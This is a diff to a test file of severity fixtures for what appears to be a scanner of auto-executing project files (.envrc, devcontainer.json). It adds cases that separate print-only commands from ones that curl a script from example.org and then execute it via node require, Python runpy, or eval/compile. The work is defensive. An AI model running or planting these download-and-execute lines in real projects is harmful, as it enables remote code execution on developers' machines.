@@ -172,7 +172,7 @@ DIFFERENTIAL_CASES = [
         ".envrc",
         "curl --output /tmp/setup.py https://example.org/setup.py\n"
         "python3 -c \"exec(open('/tmp/setup.py').read())\"\n",
-        "high",
+        "critical",
     ),
     (
         "envrc_download_then_echo_path_medium",
@@ -432,6 +432,47 @@ DIFFERENTIAL_CASES = [
      '{"postCreateCommand": "npm test --ignore-scripts"}\n', "medium"),
     ("a7_init_npm_ignore_scripts_test_high", ".devcontainer/devcontainer.json",
      '{"initializeCommand": "npm --ignore-scripts test"}\n', "high"),
+    # --- autoexec9: amended rule C (inline interpreter code-loading vs print-only) ---
+    (
+        "a9_envrc_download_then_node_e_require_critical",
+        ".envrc",
+        "curl --output /tmp/x.js https://example.org/x.js\n"
+        "node -e \"require('/tmp/x.js')\"\n",
+        "critical",
+    ),
+    (
+        "a9_envrc_download_then_python_c_runpy_critical",
+        ".envrc",
+        "curl --output /tmp/x.py https://example.org/x.py\n"
+        "python3 -c \"import runpy; runpy.run_path('/tmp/x.py')\"\n",
+        "critical",
+    ),
+    (
+        "a9_envrc_download_then_python_c_eval_compile_critical",
+        ".envrc",
+        "curl --output /tmp/x.py https://example.org/x.py\n"
+        "python3 -c \"eval(compile(open('/tmp/x.py').read(),'x','exec'))\"\n",
+        "critical",
+    ),
+    (
+        "a9_envrc_download_then_node_e_console_log_high",
+        ".envrc",
+        "curl --output /tmp/x.js https://example.org/x.js\n"
+        "node -e \"console.log('/tmp/x.js')\"\n",
+        "high",
+    ),
+    (
+        "a9_devcontainer_init_node_e_console_log_high",
+        ".devcontainer/devcontainer.json",
+        '{"initializeCommand": "node -e \\"console.log(\'./README.md\')\\""}\n',
+        "high",
+    ),
+    (
+        "a9_devcontainer_postcreate_node_e_console_log_medium",
+        ".devcontainer/devcontainer.json",
+        '{"postCreateCommand": "node -e \\"console.log(\'./README.md\')\\""}\n',
+        "medium",
+    ),
 ]
 
 EXTRA_FILES = {
